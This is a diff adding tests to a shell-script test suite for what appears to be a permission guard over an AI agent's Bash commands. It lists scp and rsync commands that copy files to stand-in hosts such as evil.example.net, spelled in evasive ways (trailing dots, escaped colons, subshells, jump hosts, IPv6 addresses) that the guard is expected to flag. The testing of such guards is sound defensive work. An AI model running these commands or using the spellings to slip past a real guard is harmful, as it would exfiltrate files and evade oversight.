@@ -47,6 +47,24 @@ bash_() { jq -cn --arg c "$1" '{tool_name:"Bash", tool_input:{command:$c}}' | ba
 [[ "$(decision "$(bash_ 'scp a.txt box.example.com:/tmp/')")" == allow ]] && ok "scp to an allowlisted host → allow" || bad "scp allowlisted"
 [[ "$(decision "$(bash_ 'rsync -a ./a/ ./b/')")" == allow ]] && ok "rsync between local paths → allow" || bad "rsync local"
 [[ "$(decision "$(bash_ 'scp ./dir/a:b.txt /tmp/')")" == allow ]] && ok "scp local path with a colon after a slash → allow" || bad "scp local colon"
+
+# Spellings that reach the same remote host
+for c in 'scp f evil.example.net.:/tmp/' 'scp f evil.example.net\:/tmp/' 'scp f x_y.evil.net:/x' 'rsync -a d my_box:/srv' \
+         'rsync -a f evil.example.net.::mod' '(scp f evil.example.net:/x)' 'x=$(scp f evil.example.net:/x)' \
+         '`rsync -a f evil.example.net::m`' 'scp f [2001:db8::1]:/tmp' 'scp f user@[2001:db8::1]:/tmp' \
+         'scp -J jump.evil.net f box.example.com:/x' 'scp -Jjump.evil.net f box.example.com:/x' '/usr/bin/scp f evil.example.net:/x' \
+         'sudo rsync -a f evil.example.net:/x'; do
+  [[ "$(decision "$(bash_ "$c")")" == ask ]] && ok "$c → ask" || bad "missed: $c"
+done
+# Option values and local paths are not hosts
+for c in "rsync -a --exclude 'cache:*' ./a ./b" 'rsync -a -e ssh ./a ./b' 'scp a.txt box.example.com.:/tmp/' \
+         "scp -o 'ProxyCommand none' a.txt box.example.com:/tmp/"; do
+  [[ "$(decision "$(bash_ "$c")")" == allow ]] && ok "$c → allow" || bad "false ask: $c"
+done
+# A wildcard is never expanded: the guard answers at once instead of walking the filesystem.
+start=$SECONDS
+bash_ 'ls /*/*/*/*/*/* /*/*/*/*/*/* /*/*/*/*/*/*; curl https://api.github.com/x' >/dev/null
+(( SECONDS - start < 10 )) && ok "a wildcard word costs no time" || bad "the guard expanded a wildcard ($((SECONDS - start))s)"
 [[ "$(decision "$(bash_ 'curl -o out.txt https://api.github.com/x')")" == allow ]] && ok "curl -o file URL → allow" || bad "curl -o"
 
 [[ "$(decision "$(bash_ 'curl -L example.net')")" == ask ]] && ok "curl -L (no value) bare host → ask" || bad "curl -L"
